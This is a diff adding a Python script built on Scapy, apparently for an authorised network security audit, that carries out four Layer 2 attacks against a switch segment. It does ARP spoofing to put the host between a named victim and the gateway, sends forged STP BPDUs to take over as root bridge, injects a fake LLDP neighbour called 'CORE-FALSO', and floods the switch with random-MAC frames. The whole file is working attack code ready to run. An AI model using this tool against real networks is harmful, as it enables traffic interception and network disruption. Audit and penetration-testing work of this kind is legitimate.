@@ -1,0 +1,109 @@
+#!/usr/bin/env python3
+"""ataque-l2: ataques de Capa 2 de la auditoría de la zona Sur (A1–A4), con Scapy.
+
+    ataque-l2 arp      [--segundos 20]   A1 ARP spoofing: se hace pasar por el gateway ante
+                                          la víctima y por la víctima ante el gateway (MiTM)
+    ataque-l2 bpdu     [--segundos 20]   A2 BPDU de configuración con prioridad 0 (root falso)
+    ataque-l2 lldp     [--segundos 20]   A3 inyección LLDP: anuncia un vecino falso «CORE-FALSO»
+    ataque-l2 macflood [--tramas 3000]   A4 MAC flooding: tramas con MAC de origen aleatorias
+
+Corre en atk-L2 (172.20.2.66, puerto Gi0/3 del sw-Sur). Cada ataque imprime una línea
+JSON al terminar (para el registro de la auditoría).
+"""
+import argparse
+import json
+import random
+import struct
+import time
+
+from scapy.all import (ARP, LLC, STP, Dot3, Ether, Raw, conf, get_if_hwaddr, getmacbyip,
+                       sendp)
+
+conf.verb = 0
+IFACE = "eth0"
+GW = "172.20.2.1"
+VICTIMA = "172.20.2.11"          # usu-S1
+
+
+def a1_arp(seg):
+    yo = get_if_hwaddr(IFACE)
+    mac_v, mac_gw = getmacbyip(VICTIMA), getmacbyip(GW)
+    if not mac_v or not mac_gw:
+        print(f"[!] sin respuesta ARP: víctima={mac_v} gw={mac_gw} (¿DAI ya filtra?)")
+    mac_v = mac_v or "ff:ff:ff:ff:ff:ff"
+    mac_gw = mac_gw or "ff:ff:ff:ff:ff:ff"
+    # respuestas ARP falsas: «GW está en mi MAC» a la víctima y «víctima está en mi MAC» al GW
+    a_v = Ether(src=yo, dst=mac_v) / ARP(op=2, psrc=GW, hwsrc=yo, pdst=VICTIMA, hwdst=mac_v)
+    a_gw = Ether(src=yo, dst=mac_gw) / ARP(op=2, psrc=VICTIMA, hwsrc=yo, pdst=GW, hwdst=mac_gw)
+    n, fin = 0, time.time() + seg
+    while time.time() < fin:
+        sendp([a_v, a_gw], iface=IFACE)
+        n += 2
+        time.sleep(1)
+    return {"tramas": n, "atacante": yo, "victima": [VICTIMA, mac_v], "gw": [GW, mac_gw]}
+
+
+def a2_bpdu(seg):
+    yo = get_if_hwaddr(IFACE)
+    bpdu = (Dot3(dst="01:80:c2:00:00:00", src=yo) / LLC(dsap=0x42, ssap=0x42, ctrl=3)
+            / STP(proto=0, version=0, bpdutype=0, bpduflags=0, rootid=0, rootmac=yo, pathcost=0,
+                  bridgeid=0, bridgemac=yo, portid=0x8001, age=0, maxage=20, hellotime=2,
+                  fwddelay=15))
+    n, fin = 0, time.time() + seg
+    while time.time() < fin:
+        sendp(bpdu, iface=IFACE)
+        n += 1
+        time.sleep(2)
+    return {"tramas": n, "root_falso": f"0/{yo}"}
+
+
+def tlv(tipo, valor):
+    return struct.pack("!H", (tipo << 9) | len(valor)) + valor
+
+
+def a3_lldp(seg):
+    yo = get_if_hwaddr(IFACE)
+    mac = bytes.fromhex(yo.replace(":", ""))
+    cuerpo = (tlv(1, b"\x04" + mac)                  # Chassis ID (subtipo 4 = MAC)
+              + tlv(2, b"\x05" + b"Gi9/9")           # Port ID (subtipo 5 = nombre de interfaz)
+              + tlv(3, struct.pack("!H", 120))       # TTL
+              + tlv(4, b"Uplink al nucleo")          # Port Description
+              + tlv(5, b"CORE-FALSO")                # System Name
+              + tlv(6, b"Cisco IOS - equipo falso inyectado por atk-L2")
+              + tlv(7, b"\x00\x14\x00\x14")          # capacidades: bridge + router
+              + tlv(0, b""))                         # End of LLDPDU
+    trama = Ether(dst="01:80:c2:00:00:0e", src=yo, type=0x88CC) / Raw(cuerpo)
+    n, fin = 0, time.time() + seg
+    while time.time() < fin:
+        sendp(trama, iface=IFACE)
+        n += 1
+        time.sleep(2)
+    return {"tramas": n, "vecino_falso": "CORE-FALSO / Gi9/9"}
+
+
+def a4_macflood(tramas):
+    lote = []
+    for _ in range(tramas):
+        src = "02:%02x:%02x:%02x:%02x:%02x" % tuple(random.randint(0, 255) for _ in range(5))
+        lote.append(Ether(src=src, dst="ff:ff:ff:ff:ff:ff") /
+                    ARP(op=1, psrc="172.20.2.200", pdst="172.20.2.201", hwsrc=src))
+    t = time.time()
+    sendp(lote, iface=IFACE, inter=0.002)
+    return {"tramas": tramas, "macs_distintas": tramas, "duracion_s": round(time.time() - t, 1)}
+
+
+def main():
+    ap = argparse.ArgumentParser()
+    ap.add_argument("ataque", choices=["arp", "bpdu", "lldp", "macflood"])
+    ap.add_argument("--segundos", type=float, default=20)
+    ap.add_argument("--tramas", type=int, default=3000)
+    a = ap.parse_args()
+    t0 = time.strftime("%Y-%m-%dT%H:%M:%S")
+    print(f"[*] {a.ataque} desde {get_if_hwaddr(IFACE)} ({t0})", flush=True)
+    r = {"arp": lambda: a1_arp(a.segundos), "bpdu": lambda: a2_bpdu(a.segundos),
+         "lldp": lambda: a3_lldp(a.segundos), "macflood": lambda: a4_macflood(a.tramas)}[a.ataque]()
+    print(json.dumps({"ataque": a.ataque, "inicio": t0, **r}, ensure_ascii=False))
+
+
+if __name__ == "__main__":
+    main()
